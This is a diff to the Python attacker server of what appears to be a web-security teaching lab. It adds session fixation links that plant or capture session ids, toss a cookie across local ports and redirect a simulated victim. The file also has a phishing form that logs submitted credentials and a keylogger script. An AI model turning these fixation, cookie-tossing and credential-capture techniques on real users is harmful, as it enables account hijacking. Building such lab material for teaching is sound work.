@@ -10,12 +10,14 @@ bot and the targets reach it directly on `nordvik`.
   GET /log.txt       the last 200 log lines, as text/plain
   GET /              "Loot": the last 30 lines, HTML-escaped, refreshed every 3 s, no scripts
   GET /<kind>/<page>/<mode>   an attacker page from /opt/pages (PAGES), for one lesson mode (logged)
+  GET /phish/portal-sid/<mode>, /phish/portal-sid-issued/<mode>, /phish/sso/<mode>,
+      /phish/sso-issued/<mode>   the A07 session fixation links: log a session id, 303 to the target
   POST /phish/portal/<mode>   the phishing form: logs the body, 303 back to the real portal
   GET /pages/<file>  the attacker pages' scripts and stylesheet (STATIC)
   anything else      404
 
 The attacker pages (the A01 CSRF decoys and the phishing look-alike) are fixed files loaded once at
-start; a request picks one by an exact (kind, page) key and a mode from MODES, so no request path ever
+start; the A07 fixation pages are PAGES entries of kind "redirect", handled in code with no file; a request picks one by an exact (kind, page) key and a mode from MODES, so no request path ever
 reaches the file system. Their placeholders are replaced with constants: {{portal}} (the lesson
 mode's portal base, as the browser reaches it), {{portal_origin}}, {{presenter}} and {{mode}}. The
 gateway lets the presenter frame /csrf/ and /phish/ (they open in the Victim pane); nothing else.
@@ -28,6 +30,7 @@ empties it; it is trimmed to its last lines when it passes MAX_LOG_BYTES, so mem
 """
 
 import html
+import http.client
 import ipaddress
 import os
 import re
@@ -36,11 +39,12 @@ import threading
 from collections import deque
 from datetime import datetime, timezone
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
-from urllib.parse import unquote
+from urllib.parse import parse_qs, unquote, urlsplit
 
 PORT = 8000
 PAGES_DIR = "/opt/pages"
-# (kind, page) -> (file in PAGES_DIR, the portal variant whose modes it attacks). The keys and
+# (kind, page) -> (file in PAGES_DIR, or "redirect" for a page handled in code, and the variant whose
+# modes it attacks). The keys and
 # PAGE_ROUTE match packages/trace/src/attacker-pages.ts (ATTACKER_PAGES, ATTACKER_PAGE), which the
 # presenter and the victim bot check against; test/unit/attacker-pages.test.ts compares them.
 PAGES = {
@@ -51,7 +55,12 @@ PAGES = {
     ("csrf", "sharing"): ("csrf-sharing.html", "csrf-token-unchecked"),
     ("csrf", "sharing-notoken"): ("csrf-sharing-notoken.html", "csrf-token-unchecked"),
     ("phish", "portal"): ("phish-portal.html", "open-redirect"),
+    ("phish", "portal-sid"): ("redirect", "session-id-in-url"),
+    ("phish", "portal-sid-issued"): ("redirect", "session-id-in-url"),
+    ("phish", "sso"): ("redirect", "session-fixation"),
+    ("phish", "sso-issued"): ("redirect", "session-fixation"),
 }
+REDIRECT = "redirect"
 MODES = ("vulnerable", "naive", "fixed")
 # /pages/<file> -> its content type.
 STATIC = {
@@ -67,6 +76,14 @@ MAX_LOG_BYTES = 1024 * 1024
 LOG_LINES = 200
 LOOT_LINES = 30
 # C0 controls (tab and newlines included), DEL and C1 controls, plus the Unicode line separators.
+# The A07 session fixation ids: the attacker's own picks (portal sid, intranet PHP session id), and the
+# shapes an id the target issued must have before the collector passes it on.
+PORTAL_SID = "a7" * 32
+SSO_SID = "fixatedbyattacker7a7a7a7a7a7a7a7"
+SSO_COOKIE = "NORDVIK_SSO"
+ISSUED_SID = re.compile(r"[0-9a-f]{64}")
+ISSUED_SSO = re.compile(r"[A-Za-z0-9,-]{22,128}")
+UPSTREAM_TIMEOUT = 3
 CONTROL = re.compile(r"[\x00-\x1f\x7f-\x9f  ]")
 
 KEYLOGGER = """(() => {
@@ -118,6 +135,7 @@ def port_env(name, default):
 
 
 PORTAL_ORIGIN = "http://127.0.0.1:%s" % port_env("PORTAL_PORT", "8082")
+INTRANET_ORIGIN = "http://127.0.0.1:%s" % port_env("INTRANET_PORT", "8083")
 PRESENTER_ORIGIN = "http://127.0.0.1:%s" % port_env("PRESENTER_PORT", "8080")
 PAGE_CSP = (
     "default-src 'none'; script-src 'self'; style-src 'self' {p}; img-src 'self' {p}; "
@@ -131,7 +149,7 @@ def load(name):
 
 
 # Read once at start: a missing file stops the collector instead of failing a lesson later.
-TEMPLATES = {key: load(name) for key, (name, _) in PAGES.items()}
+TEMPLATES = {key: load(name) for key, (name, _) in PAGES.items() if name != REDIRECT}
 STATIC_FILES = {name: load(name).encode() for name in STATIC}
 
 
@@ -148,7 +166,46 @@ def render(key, mode):
 
 # Every page in every mode, rendered once at start: an unknown placeholder (a KeyError) stops the
 # collector here instead of failing one lesson's page later.
-RENDERED = {(key, mode): render(key, mode) for key in PAGES for mode in MODES}
+RENDERED = {(key, mode): render(key, mode) for key in TEMPLATES for mode in MODES}
+
+
+def upstream(host, port, path):
+    """GET http://<host>:<port><path> without following redirects: (status, Location, [Set-Cookie]),
+    the body unread, or None.
+
+    `path` is built from constants and a mode from MODES only. Any failure (refused, timed out, not
+    HTTP) is None."""
+    conn = http.client.HTTPConnection(host, port, timeout=UPSTREAM_TIMEOUT)
+    try:
+        conn.request("GET", path)
+        res = conn.getresponse()
+        return res.status, res.getheader("Location") or "", res.msg.get_all("Set-Cookie") or []
+    except (OSError, http.client.HTTPException):
+        return None
+    finally:
+        conn.close()
+
+
+def issued_sid(mode):
+    """The sid the portal's session-id-in-url login issues for `mode` (from its Location), or None."""
+    res = upstream("portal", 3000, "/v/session-id-in-url/%s/login" % mode)
+    if not res:
+        return None
+    sid = parse_qs(urlsplit(res[1]).query).get("sid", [""])[0]
+    return sid if ISSUED_SID.fullmatch(sid) else None
+
+
+def issued_sso(mode):
+    """The NORDVIK_SSO id the intranet's session-fixation sign-in issues for `mode`, or None."""
+    res = upstream("intranet", 8080, "/v/session-fixation/%s/sso/login" % mode)
+    if not res:
+        return None
+    for header in res[2]:
+        name, _, rest = header.partition("=")
+        value = rest.split(";", 1)[0]
+        if name.strip() == SSO_COOKIE and ISSUED_SSO.fullmatch(value):
+            return value
+    return None
 
 
 def page_key(route):
@@ -242,10 +299,39 @@ class Handler(BaseHTTPRequestHandler):
         if name in STATIC:
             return self.reply(200, STATIC_FILES[name], STATIC[name])
         found = page_key(route)
+        if found and PAGES[found[0]][0] == REDIRECT:
+            self.record()
+            return self.fixation(found[0][1], found[1])
         if found:
             self.record()
             return self.reply(200, RENDERED[found], "text/html; charset=utf-8", PAGE_CSP)
         self.reply(404)
+
+    def fixation(self, page, mode):
+        """An A07 fixation link: log the session id, then 303 to the target's sign-in for `mode`."""
+        cookie = None
+        if page in ("portal-sid", "portal-sid-issued"):
+            sid = PORTAL_SID if page == "portal-sid" else issued_sid(mode)
+            value = "sid=%s" % sid
+            location = "%s/v/session-id-in-url/%s/login?sid=%s" % (PORTAL_ORIGIN, mode, sid)
+        else:
+            sid = SSO_SID if page == "sso" else issued_sso(mode)
+            value = "%s=%s" % (SSO_COOKIE, sid)
+            # Cookie tossing: every 127.0.0.1 port is the same cookie host, so the intranet gets it.
+            cookie = "%s; Path=/v/session-fixation/%s/; SameSite=Lax" % (value, mode)
+            location = "%s/v/session-fixation/%s/sso/login" % (INTRANET_ORIGIN, mode)
+        if sid is None:
+            return self.reply(502, b"The page could not be loaded.", "text/plain; charset=utf-8")
+        stamp = datetime.now(timezone.utc).strftime("%Y-%m-%dT%H:%M:%SZ")
+        append("%s fixation: %s" % (stamp, value))
+        self.send_response(303)
+        if cookie:
+            self.send_header("Set-Cookie", cookie)
+        self.send_header("Location", location)
+        self.send_header("X-Content-Type-Options", "nosniff")
+        self.send_header("Cache-Control", "no-store")
+        self.send_header("Content-Length", "0")
+        self.end_headers()
 
     def do_POST(self):
         route = self.route()
